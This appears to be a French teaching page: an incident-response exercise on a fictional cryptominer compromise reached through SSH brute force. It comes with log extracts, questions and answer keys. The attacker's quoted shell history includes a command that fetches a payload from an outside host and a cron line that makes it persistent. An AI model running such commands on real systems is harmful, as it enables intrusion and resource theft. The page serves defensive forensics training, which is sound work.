@@ -1,0 +1,442 @@
+<div class="sequence-overview">
+<section id="objectifs" class="objectives">
+<h3>Objectifs</h3>
+<ul>
+<li>Trier des traces : bruit de fond, indice, preuve.</li>
+<li>Reconstituer la chronologie d’une compromission en séparant fait
+observé et déduction.</li>
+<li>Ordonner une réponse : contenir, préserver les preuves, éradiquer,
+restaurer, corriger.</li>
+<li>Rédiger une fiche d’incident exploitable par un responsable.</li>
+</ul>
+</section>
+<section id="prérequis" class="prerequisites">
+<h3>Prérequis</h3>
+<ul>
+<li>Proxy inverse Nginx devant un conteneur, nftables, SSH (P08 à
+P11).</li>
+<li>Sauvegarde, RPO, RTO, reconstruction (P12 à P14).</li>
+<li>Violation de données et registre (Bloc 3, RGPD).</li>
+</ul>
+</section>
+<section id="sommaire" class="outline">
+<h3>Sommaire</h3>
+<table>
+<thead>
+<tr>
+<th>Partie</th>
+<th>Contenu</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>Trier les traces</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Reconstituer la chronologie</td>
+</tr>
+<tr>
+<td>3</td>
+<td>Qualifier l’attaque</td>
+</tr>
+<tr>
+<td>4</td>
+<td>Ordonner la réponse</td>
+</tr>
+<tr>
+<td>5</td>
+<td>La fiche d’incident</td>
+</tr>
+</tbody>
+</table>
+</section>
+</div>
+<h3 id="consignes">Consignes</h3>
+<p>Seul ou en binôme, sur papier ou dans un fichier texte.
+<strong>IA</strong> : interdite, l’interprétation des traces est la
+compétence travaillée. Chaque affirmation de vos réponses doit citer le
+document qui la fonde : « Doc 2, 02:11:07 ».</p>
+<p><strong>Le contexte.</strong> <code>web01</code> est l’instance
+Debian 13 de notre infrastructure : Nginx en proxy inverse HTTPS devant
+l’application de l’espace de formation (un conteneur qui écoute sur
+<code>127.0.0.1:8080</code>). Lundi matin à 8 h 40, les utilisateurs
+signalent que le site est très lent, puis qu’il renvoie des erreurs 504.
+Vous êtes l’administrateur d’astreinte : on vous confie les relevés
+ci-dessous. Toutes les adresses et tous les noms sont fictifs.</p>
+<h3 id="les-documents">Les documents</h3>
+<p><strong>Doc 1 — Un fichier de configuration SSH</strong>, créé le 3
+décembre.</p>
+<pre class="text"><code># /etc/ssh/sshd_config.d/50-stage.conf
+# Temporaire : le stagiaire n&#39;a pas encore de clé
+Match User stage
+    PasswordAuthentication yes</code></pre>
+<p><strong>Doc 2 — Le journal du service SSH</strong>, la nuit du 13 au
+14 décembre (extrait).</p>
+<pre class="text"><code>$ journalctl -u ssh --since &quot;2026-12-14 01:50&quot; | grep -c &quot;Failed password&quot;
+1874
+$ journalctl -u ssh --since &quot;2026-12-14 01:50&quot; | grep -v &quot;Failed password&quot;
+Dec 14 02:11:07 web01 sshd-session[48211]: Accepted password for stage
+    from 203.0.113.45 port 50412 ssh2
+Dec 14 02:11:07 web01 sshd-session[48211]: pam_unix(sshd:session):
+    session opened for user stage(uid=1002)</code></pre>
+<p>Les 1 874 échecs viennent tous de <code>203.0.113.45</code>, entre
+01:52 et 02:10, pour les comptes <code>root</code>, <code>admin</code>,
+<code>ubuntu</code>, <code>debian</code>, <code>test</code> et
+<code>stage</code>.</p>
+<p><strong>Doc 3 — Le journal système</strong> (extrait,
+<code>journalctl --since &quot;2026-12-14 02:11&quot;</code>).</p>
+<pre class="text"><code>Dec 14 02:11:40 web01 sudo[48260]: stage : user NOT in sudoers ;
+    TTY=pts/0 ; PWD=/home/stage ; USER=root ; COMMAND=/usr/bin/bash
+Dec 14 02:15:01 web01 CRON[48302]: (stage) CMD
+    (/tmp/.x/kworker -c /tmp/.x/c.json &gt;/dev/null 2&gt;&amp;1)
+Dec 14 02:20:01 web01 CRON[48355]: (stage) CMD
+    (/tmp/.x/kworker -c /tmp/.x/c.json &gt;/dev/null 2&gt;&amp;1)</code></pre>
+<p><strong>Doc 4 — L’historique de commandes du compte</strong>
+(<code>/home/stage/.bash_history</code>).</p>
+<pre class="text"><code>uname -a; id
+sudo -i
+cd /tmp &amp;&amp; mkdir .x &amp;&amp; cd .x
+curl -s http://198.51.100.23/k.tgz | tar xz
+(crontab -l; echo &quot;*/5 * * * * /tmp/.x/kworker -c /tmp/.x/c.json \
+    &gt;/dev/null 2&gt;&amp;1&quot;) | crontab -
+ls -la /srv /var/lib/docker
+exit</code></pre>
+<p><strong>Doc 5 — L’état de la machine, relevé à 8 h 50.</strong></p>
+<pre class="text"><code>$ ps -eo pid,user,%cpu,%mem,etime,comm --sort=-%cpu | head -2
+    PID USER   %CPU %MEM  ELAPSED COMMAND
+  48303 stage   396 58.1 06:35:12 kworker
+$ ss -tnp | grep kworker
+ESTAB 0 0 10.0.0.12:41870 198.51.100.23:3333 users:((&quot;kworker&quot;,pid=48303))
+$ ls -ld /srv/formation /var/lib/docker
+drwxr-x--- 5 root root 4096 Dec  2 18:03 /srv/formation
+drwx--x--- 9 root root 4096 Nov  9 14:21 /var/lib/docker</code></pre>
+<p><strong>Doc 6 — Le journal d’accès Nginx</strong> (extrait, même
+nuit).</p>
+<pre class="text"><code>192.0.2.77 - - [14/Dec/2026:01:13:52 +0100] &quot;GET /.env HTTP/1.1&quot; 404 153
+192.0.2.77 - - [14/Dec/2026:01:13:53 +0100] &quot;GET /wp-login.php HTTP/1.1&quot; 404 153
+192.0.2.77 - - [14/Dec/2026:01:13:53 +0100] &quot;GET /phpmyadmin/ HTTP/1.1&quot; 404 153
+10.8.0.4 - - [14/Dec/2026:08:41:16 +0100] &quot;GET /cours/nsi HTTP/2.0&quot; 504 167</code></pre>
+<h3 id="partie-1-trier-les-traces">Partie 1 — Trier les traces</h3>
+<ol type="1">
+<li>Le Doc 6 montre des requêtes vers <code>/.env</code>,
+<code>/wp-login.php</code> et <code>/phpmyadmin/</code>. Est-ce
+l’attaque qui a compromis <code>web01</code> ? Justifiez avec deux
+éléments du document.</li>
+<li>Pour chaque document, dites s’il contient surtout du <strong>bruit
+de fond</strong> (ce que subit tout serveur exposé), un
+<strong>indice</strong> (rend une hypothèse plus probable) ou une
+<strong>preuve</strong> (établit un fait). Un document peut contenir
+plusieurs catégories.</li>
+</ol>
+<p><strong>Notez</strong> la ligne qui, à elle seule, prouve que
+quelqu’un est entré.</p>
+<h3 id="partie-2-reconstituer-la-chronologie">Partie 2 — Reconstituer la
+chronologie</h3>
+<p>Sur votre feuille, construisez une chronologie de 6 à 8 lignes, du 3
+décembre à 8 h 50 le 14, en quatre colonnes : <strong>date et
+heure</strong>, <strong>document</strong>, <strong>fait
+observé</strong>, <strong>ce que j’en déduis</strong>.</p>
+<p>Puis répondez :</p>
+<ol type="1">
+<li>Le mot de passe du compte <code>stage</code> a-t-il été « deviné » ?
+Quelle partie de votre réponse est un fait, quelle partie est une
+déduction ?</li>
+<li>Le Doc 4 est un historique écrit par le compte compromis. Quelle
+confiance lui accorder ? Quelle autre source confirme ou contredit ce
+qu’il contient ?</li>
+<li>Pourquoi le site renvoie-t-il des erreurs 504 à 8 h 41 ? Reliez au
+moins deux documents.</li>
+</ol>
+<h3 id="partie-3-qualifier-lattaque">Partie 3 — Qualifier l’attaque</h3>
+<ol type="1">
+<li>Associez chaque étape de l’attaque à une technique de la base MITRE
+ATT&amp;CK.</li>
+</ol>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>Identifiant</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Force brute (essais de mots de passe)</td>
+<td>T1110</td>
+</tr>
+<tr>
+<td>Utilisation d’un compte valide</td>
+<td>T1078</td>
+</tr>
+<tr>
+<td>Tâche planifiée : cron</td>
+<td>T1053.003</td>
+</tr>
+<tr>
+<td>Détournement de ressources (minage, calcul)</td>
+<td>T1496</td>
+</tr>
+</tbody>
+</table>
+<ol start="2" type="1">
+<li>Pour chaque critère <strong>D, I, C</strong>, dites ce qui est
+atteint, ce qui est menacé et ce qui ne l’est pas, d’après les traces.
+Le Doc 5 dit quelque chose d’important sur <code>/srv/formation</code> :
+quoi ?</li>
+<li>L’attaquant a-t-il obtenu les droits root ? Distinguez ce que
+prouvent les traces et ce qu’elles ne permettent pas d’exclure.</li>
+</ol>
+<h3 id="partie-4-ordonner-la-réponse">Partie 4 — Ordonner la
+réponse</h3>
+<p>Voici huit actions. Classez-les dans l’ordre où vous les feriez,
+regroupées en quatre temps : <strong>contenir</strong>,
+<strong>préserver</strong>, <strong>éradiquer et restaurer</strong>,
+<strong>corriger</strong>. Justifiez les deux premières et une action
+que vous refusez de faire trop tôt.</p>
+<table>
+<colgroup>
+<col style="width: 5%" />
+<col style="width: 94%" />
+</colgroup>
+<thead>
+<tr>
+<th>Repère</th>
+<th>Action</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>A</td>
+<td>Tuer le processus <code>kworker</code> avec
+<code>kill -9</code>.</td>
+</tr>
+<tr>
+<td>B</td>
+<td>Créer un instantané (snapshot) du disque de l’instance chez
+l’hébergeur.</td>
+</tr>
+<tr>
+<td>C</td>
+<td>Bloquer avec nftables les connexions sortantes vers
+<code>198.51.100.23</code> et l’accès SSH par mot de passe.</td>
+</tr>
+<tr>
+<td>D</td>
+<td>Copier les journaux (<code>journalctl</code>, Nginx) et
+<code>/tmp/.x</code> hors de la machine, avec leur empreinte
+SHA-256.</td>
+</tr>
+<tr>
+<td>E</td>
+<td>Supprimer le fichier <code>50-stage.conf</code>, n’autoriser que les
+clés, et limiter SSH aux adresses de l’établissement.</td>
+</tr>
+<tr>
+<td>F</td>
+<td>Reconstruire <code>web01</code> à partir d’une instance propre et de
+la sauvegarde de <code>/srv/formation</code>.</td>
+</tr>
+<tr>
+<td>G</td>
+<td>Désactiver le compte <code>stage</code> et vider sa crontab.</td>
+</tr>
+<tr>
+<td>H</td>
+<td>Prévenir le responsable et ouvrir la fiche d’incident.</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Pour aller plus loin.</strong> Après F, comment vérifier que
+la sauvegarde restaurée n’est pas elle-même compromise ? Quel lien avec
+le RPO ?</p>
+<h3 id="partie-5-la-fiche-dincident">Partie 5 — La fiche d’incident</h3>
+<p>Rédigez la fiche destinée au responsable (une demi-page) avec ces
+rubriques : <strong>résumé en deux phrases</strong> ;
+<strong>chronologie</strong> (reprise de la partie 2, abrégée) ;
+<strong>impact</strong> DICP ; <strong>cause</strong> et <strong>facteur
+aggravant</strong> ; <strong>actions menées</strong> ; <strong>mesures
+pour éviter la récidive</strong> (trois au plus, classées) ;
+<strong>données personnelles</strong> : y a-t-il une violation de
+données au sens du RGPD ? Faut-il notifier la CNIL, ou seulement
+inscrire l’incident au registre ? Justifiez.</p>
+<h3 id="vérification-avant-de-terminer">Vérification avant de
+terminer</h3>
+<ul class="task-list">
+<li><label><input type="checkbox"></input>Chacune de mes affirmations cite un
+document et une heure.</label></li>
+<li><label><input type="checkbox"></input>Ma chronologie sépare ce qui est
+observé de ce qui est déduit.</label></li>
+<li><label><input type="checkbox"></input>Je sais dire pourquoi les requêtes
+du Doc 6 ne sont pas l’attaque.</label></li>
+<li><label><input type="checkbox"></input>Mon ordre de réponse préserve les
+preuves avant de les détruire.</label></li>
+<li><label><input type="checkbox"></input>Ma fiche d’incident tient en une
+demi-page et se termine par des mesures classées.</label></li>
+</ul>
+<details class="corriges"><summary>Corrigés — à ouvrir après avoir cherché</summary>
+<h3 id="partie-1">Partie 1</h3>
+<ol type="1">
+<li>Non. Le Doc 6 montre un <strong>balayage automatique</strong> :
+trois chemins classiques en une seconde (<code>/.env</code>, WordPress,
+phpMyAdmin), tous en <strong>404</strong>, à 01:13, depuis une autre
+adresse (<code>192.0.2.77</code>) que celle qui entre par SSH
+(<code>203.0.113.45</code>). C’est le bruit de fond de tout serveur
+exposé. La seule ligne utile du Doc 6 est la dernière : le 504 de 8 h 41
+(impact).</li>
+<li>Doc 1 : indice décisif (la faiblesse de configuration) ; Doc 2 :
+bruit (les échecs sur <code>root</code>, <code>admin</code>…) et
+<strong>preuve</strong> (« Accepted password ») ; Doc 3 : preuves (sudo
+refusé, cron exécuté) ; Doc 4 : indice, à confirmer (voir partie 2) ;
+Doc 5 : preuves de l’état à 8 h 50 ; Doc 6 : bruit, puis preuve de
+l’impact.</li>
+</ol>
+<p>Ligne qui prouve l’entrée :
+<code>Dec 14 02:11:07 … Accepted password for stage from 203.0.113.45</code>.</p>
+<h3 id="partie-2">Partie 2</h3>
+<table>
+<colgroup>
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+</colgroup>
+<thead>
+<tr>
+<th>Date et heure</th>
+<th>Doc</th>
+<th>Fait observé</th>
+<th>Déduction</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>3/12</td>
+<td>1</td>
+<td>Authentification par mot de passe autorisée pour
+<code>stage</code></td>
+<td>Faiblesse « temporaire » jamais retirée</td>
+</tr>
+<tr>
+<td>14/12 01:52–02:10</td>
+<td>2</td>
+<td>1 874 échecs depuis <code>203.0.113.45</code>, plusieurs
+comptes</td>
+<td>Force brute automatisée, par dictionnaire</td>
+</tr>
+<tr>
+<td>02:11:07</td>
+<td>2</td>
+<td>Connexion réussie de <code>stage</code> par mot de passe, même
+adresse</td>
+<td>Le mot de passe a été trouvé (faible ou courant)</td>
+</tr>
+<tr>
+<td>02:11:40</td>
+<td>3</td>
+<td><code>sudo</code> refusé pour <code>stage</code></td>
+<td>Tentative d’élévation, échouée par ce moyen</td>
+</tr>
+<tr>
+<td>02:15:01 puis toutes les 5 min</td>
+<td>3</td>
+<td>Cron de <code>stage</code> lance <code>/tmp/.x/kworker</code></td>
+<td>Persistance installée vers 02:12-02:14</td>
+</tr>
+<tr>
+<td>8 h 41</td>
+<td>6</td>
+<td>504 sur le site</td>
+<td>L’application ne répond plus à temps</td>
+</tr>
+<tr>
+<td>8 h 50</td>
+<td>5</td>
+<td><code>kworker</code> à 396 % CPU, connexion vers
+<code>198.51.100.23:3333</code></td>
+<td>Mineur de cryptomonnaie relié à un pool</td>
+</tr>
+</tbody>
+</table>
+<ol type="1">
+<li>Fait : 1 874 échecs puis un succès depuis la même adresse, sur le
+seul compte autorisé à se connecter par mot de passe. Déduction : le mot
+de passe a été trouvé par essais. On ne voit pas le mot de passe ; il
+pourrait aussi avoir fuité ailleurs (hypothèse moins probable).</li>
+<li>Confiance limitée : l’attaquant contrôle ce fichier, il aurait pu le
+modifier ou l’effacer. Ici, le Doc 3 (cron, <code>sudo</code>) et le Doc
+5 (processus, connexion, <code>/tmp/.x</code>)
+<strong>confirment</strong> ce qu’il dit. Une source que le compte
+compromis ne peut pas modifier vaut plus qu’une source qu’il
+contrôle.</li>
+<li>Le mineur occupe les 4 cœurs (Doc 5, 396 %) : le conteneur de
+l’application n’obtient plus assez de temps processeur, Nginx attend la
+réponse de <code>127.0.0.1:8080</code> puis abandonne : 504 (Doc
+6).</li>
+</ol>
+<h3 id="partie-3">Partie 3</h3>
+<ol type="1">
+<li>Essais 01:52–02:10 : <strong>T1110</strong> ; connexion avec le
+compte <code>stage</code> : <strong>T1078</strong> ; crontab :
+<strong>T1053.003</strong> ; minage : <strong>T1496</strong>.</li>
+<li><strong>D</strong> atteinte : service dégradé puis 504.
+<strong>I</strong> atteinte sur le système (crontab, fichiers dans
+<code>/tmp</code>), pas d’indice d’atteinte aux données de
+l’application. <strong>C</strong> menacée : l’attaquant a listé
+<code>/srv</code> et <code>/var/lib/docker</code> (Doc 4), mais le Doc 5
+montre que ces dossiers appartiennent à root sans droit de lecture pour
+les autres (<code>drwxr-x---</code>, <code>drwx--x---</code>) :
+<code>stage</code> n’a pas pu lire leur contenu par les droits
+ordinaires.</li>
+<li>Prouvé : <code>sudo</code> refusé (Doc 3), et toutes les traces
+d’activité sont au nom de <code>stage</code>. Non exclu : une élévation
+par une autre voie (faille du noyau, binaire mal configuré) effacerait
+justement ses traces. On ne peut donc pas <strong>garantir</strong>
+l’intégrité du système : c’est l’argument pour reconstruire plutôt que
+nettoyer.</li>
+</ol>
+<h3 id="partie-4">Partie 4</h3>
+<p>Ordre recevable : <strong>H</strong>, puis <strong>contenir</strong>
+: C (couper la sortie vers le pool et la porte d’entrée sans effacer
+quoi que ce soit) ; <strong>préserver</strong> : B puis D ;
+<strong>éradiquer et restaurer</strong> : G, A, F ;
+<strong>corriger</strong> : E (et à l’échelle de l’infrastructure :
+aucun compte par mot de passe exposé).</p>
+<ul>
+<li>C avant tout : l’attaquant est peut-être encore connecté et le
+mineur consomme la machine.</li>
+<li>B et D avant A et G : tuer le processus et vider la crontab
+détruisent des preuves (mémoire, fichiers, horaires). L’empreinte
+SHA-256 permet de prouver plus tard que les copies sont intactes.</li>
+<li>Refuser <strong>F</strong> ou <strong>A</strong> en premier :
+reconstruire tout de suite rétablit le service, mais sans preuves on ne
+saura ni comment l’attaquant est entré, ni s’il est allé plus loin.</li>
+</ul>
+<p>Pour aller plus loin : la sauvegarde de <code>/srv/formation</code>
+doit dater d’<strong>avant 02:11 le 14/12</strong>, et on compare ses
+empreintes avec les précédentes. On restaure les données, pas le système
+: l’instance est reconstruite propre. Données perdues : celles saisies
+entre la sauvegarde et l’incident, c’est le RPO.</p>
+<h3 id="partie-5-éléments-attendus">Partie 5 — Éléments attendus</h3>
+<ul>
+<li><strong>Résumé</strong> : un compte de stagiaire accessible par mot
+de passe a été forcé dans la nuit du 14/12 ; l’attaquant y a installé un
+mineur de cryptomonnaie qui a rendu le site indisponible le matin.</li>
+<li><strong>Cause</strong> : force brute réussie ; <strong>facteur
+aggravant</strong> : exception « temporaire » du 3/12 jamais retirée,
+SSH ouvert à tout Internet, aucune alerte (8 h 40 de détection, par les
+utilisateurs).</li>
+<li><strong>Mesures classées</strong> : 1. clés SSH uniquement et accès
+SSH filtré ; 2. alerte sur la charge processeur et sur les connexions
+SSH réussies inhabituelles ; 3. fail2ban ou limitation des essais.</li>
+<li><strong>RGPD</strong> : une violation de données est une atteinte à
+la sécurité entraînant destruction, perte, altération, divulgation ou
+<strong>accès non autorisé</strong> à des données personnelles. Les
+traces ne montrent pas d’accès aux données de l’application (Doc 5). Si
+l’analyse le confirme : <strong>inscription au registre interne</strong>
+avec la justification, sans notification. Si un doute subsiste sur
+l’accès aux données, la notification à la CNIL sous 72 heures se discute
+: c’est la décision du responsable de traitement, avec le DPO.</li>
+</ul>
+</details>
